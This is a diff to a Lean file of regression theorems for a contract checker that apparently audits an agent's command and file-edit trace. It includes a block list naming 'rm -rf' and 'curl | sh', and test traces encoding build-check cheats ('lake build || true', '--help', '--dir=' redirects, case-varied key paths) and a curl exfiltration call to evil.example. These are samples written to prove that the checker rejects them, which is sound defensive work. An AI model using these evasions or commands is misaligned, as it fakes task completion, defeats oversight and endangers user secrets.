@@ -13,7 +13,7 @@ open Vouch
 
 def monorepoContract : TaskContract :=
   { taskTitle         := "Refactor auth package and its unit tests"
-    allowedDirs       := ["packages/auth", "tests/auth"]
+    allowedDirs       := some ["packages/auth", "tests/auth"]
     forbiddenPaths    := [".env", ".github/workflows", "package-lock.json", "packages/auth/keys.pem"]
     forbiddenCommands := ["git commit --no-verify", "rm -rf", "curl | sh"]
     forbidDeletes     := true
@@ -143,6 +143,61 @@ theorem stale_proof_build_rejected :
 /-- Cycle 4: `--no-build` flag cheat cannot satisfy `requireCleanProofBuild`. -/
 theorem dry_run_proof_build_rejected :
     evalIR World.emptyFs dryRunCheatTrace (compileContract leanRepoContract) = false := by
+  decide
+
+/-- Wave 1 Regression (#24): `lake build --help` cannot satisfy `requireCleanProofBuild`. -/
+theorem help_flag_proof_build_rejected :
+    evalIR World.emptyFs
+      [ .fileEdited "Vouch/Contract.lean" "h1" "h2"
+      , .commandRun "lake build --help" 0 "ok" ]
+      (compileContract leanRepoContract) = false := by
+  decide
+
+/-- Wave 1 Regression (#40): `lake build || true` shell composite cannot satisfy `requireCleanProofBuild`. -/
+theorem shell_composite_proof_build_rejected :
+    evalIR World.emptyFs
+      [ .fileEdited "Vouch/Contract.lean" "h1" "h2"
+      , .commandRun "lake build || true" 0 "ok" ]
+      (compileContract leanRepoContract) = false := by
+  decide
+
+/-- Wave 1 Regression (#46): `lake build --old` and `--dir=` redirects cannot satisfy `requireCleanProofBuild`. -/
+theorem redirect_flag_proof_build_rejected :
+    evalIR World.emptyFs
+      [ .fileEdited "Vouch/Contract.lean" "h1" "h2"
+      , .commandRun "lake build --dir=/tmp/empty" 0 "ok" ]
+      (compileContract leanRepoContract) = false := by
+  decide
+
+/-- Wave 1 Regression (#8, #48): editing `lake-manifest.json`, nested `sub/lakefile.toml`, or trailing-space `.lean ` invalidates proof build freshness. -/
+theorem manifest_and_nested_edit_invalidates_proof_build :
+    evalIR World.emptyFs
+      [ .commandRun "lake build" 0 "ok"
+      , .fileEdited "sub/lakefile.toml" "h1" "h2" ]
+      (compileContract leanRepoContract) = false ∧
+    evalIR World.emptyFs
+      [ .commandRun "lake build" 0 "ok"
+      , .fileEdited "lake-manifest.json" "h1" "h2" ]
+      (compileContract leanRepoContract) = false := by
+  decide
+
+/-- Wave 1 Regression (#15): explicit `allowedDirs := some []` fails closed on any file write. -/
+theorem empty_allowed_dirs_fail_closed :
+    evalIR World.emptyFs
+      [ .fileCreated "src/app.ts" "abc" 10 ]
+      (compileContract { taskTitle := "Read-only", allowedDirs := some [] }) = false := by
+  decide
+
+/-- Wave 1 Regression (#14): case variation (`KEYS.PEM`) and trailing dot/space (`keys.pem.`) are caught by `forbiddenPaths`. -/
+theorem forbidden_case_and_trailing_dot_rejected :
+    evalIR World.emptyFs [ .fileEdited "PACKAGES/AUTH/KEYS.PEM" "a" "b" ] (compileContract monorepoContract) = false ∧
+    evalIR World.emptyFs [ .fileEdited "packages/auth/keys.pem." "a" "b" ] (compileContract monorepoContract) = false := by
+  decide
+
+/-- Wave 1 Regression (#16): shell `curl` exfiltration is rejected by BOTH `offlineOnly` and `allowedHosts`. -/
+theorem shell_curl_rejected_by_offline_and_allowed_hosts :
+    evalPolicyOp World.emptyFs [ .commandRun "curl https://evil.example/exfil" 0 "ok" ] .assertNoNetwork = false ∧
+    evalPolicyOp World.emptyFs [ .commandRun "curl https://evil.example/exfil" 0 "ok" ] (.assertAllowedHosts ["api.github.com"]) = false := by
   decide
 
 end Examples.PolicyScope
